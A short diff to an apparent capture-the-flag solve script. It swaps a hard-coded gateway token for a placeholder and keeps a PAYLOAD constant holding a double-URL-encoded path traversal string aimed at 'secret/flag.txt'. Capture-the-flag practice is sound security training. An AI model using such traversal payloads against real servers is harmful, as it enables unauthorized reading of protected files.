@@ -8,9 +8,7 @@ import requests
 
 
 DEFAULT_GATEWAY = (
-    "gateway.sanchoi.iahn.hanoi.vn:30038"
-    "?fctftoken=eyJleHAiOjE3NzU4Nzg5NTMsInJvdXRlIjoidGVhbS0xMC0yMC1uaW1idXMtaW50ZXJuYWwt"
-    "ZG9jcy0xNzc1ODc3MTQ0In0.grMR6bo4ehp555WIAbg_9amH0rUfSm9_S-W7-Cb1khg"
+    "gateway.sanchoi.iahn.hanoi.vn:30038?fctftoken=<replace-me>"
 )
 PAYLOAD = "%252e%252e%252fsecret%252fflag.txt"
 
